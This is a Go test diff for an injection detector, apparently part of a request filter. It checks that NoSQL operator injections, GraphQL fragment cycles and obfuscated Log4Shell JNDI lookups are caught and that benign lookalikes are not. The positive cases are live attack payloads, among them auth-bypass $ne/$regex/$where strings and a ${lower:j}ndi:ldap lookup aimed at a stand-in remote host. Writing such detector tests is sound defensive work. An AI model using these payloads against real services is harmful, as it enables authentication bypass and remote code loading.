@@ -39,3 +39,48 @@ func TestQueryOperatorOwnsOperand(t *testing.T) {
 		}
 	}
 }
+
+func TestNoSQLFormalGrammarExtensions(t *testing.T) {
+	positives := []struct {
+		raw  string
+		want string
+	}{
+		{`{"age":{"$mod":[2,0]}}`, ClassNoSQLiLDAPi},
+		{`{"query":{"script":{"script":"doc['a'].value > 0"}}}`, ClassNoSQLiLDAPi},
+		{`{"\u0024or":[{"user":"guest"}]}`, ClassNoSQLiLDAPi},
+		{`{"query":{"\u0024in":["admin","root"]}}`, ClassNoSQLiLDAPi},
+		{`{"$or":[{"isAdmin":true}]}`, ClassNoSQLiLDAPi},
+		{`{"$in":["admin","root"]}`, ClassNoSQLiLDAPi},
+		{`{"$ne":""}`, ClassNoSQLiLDAPi},
+		{`{"name":{"$regex":".*"}}`, ClassNoSQLiLDAPi},
+		{`{"q":{"$regex":"\u002e\u002a"}}`, ClassNoSQLiLDAPi},
+		{`{"where":"1==1"}`, ClassNoSQLiLDAPi},
+		{`{"query":"fragment A on Query { ...B } fragment B on Query { ...A } query { ...A }"}`, ClassNoSQLiLDAPi},
+		{`${ctx:requestId}`, ClassJNDI},
+		{`$${ctx:threadName}`, ClassJNDI},
+		{`${${lower:j}ndi:ldap://198.51.100.1/a}`, ClassJNDI},
+	}
+	for _, tc := range positives {
+		p := proveScalar([]byte(tc.raw))
+		if p.family != tc.want {
+			t.Errorf("proveScalar(%q) = %+v, want family %q", tc.raw, p, tc.want)
+		}
+	}
+
+	negatives := []string{
+		`{"name":{"$regex":"^alice$"}}`,
+		`{"where":"status"}`,
+		`{"where":"1==2"}`,
+		`{"$or":[{"status":"active"}]}`,
+		`{"query":"fragment A on Query { id } fragment B on Query { ...A } query { ...B }"}`,
+		`{"query":"{ user(id:1) { ... on Admin { id } } }"}`,
+		`${PORT:-8080}`,
+		`${env:HOME}`,
+		`alert http any any -> any any (content:"${jndi:"; sid:1;)`,
+	}
+	for _, raw := range negatives {
+		if p := proveScalar([]byte(raw)); p.family != "" {
+			t.Errorf("proveScalar(%q) unexpectedly matched %+v", raw, p)
+		}
+	}
+}
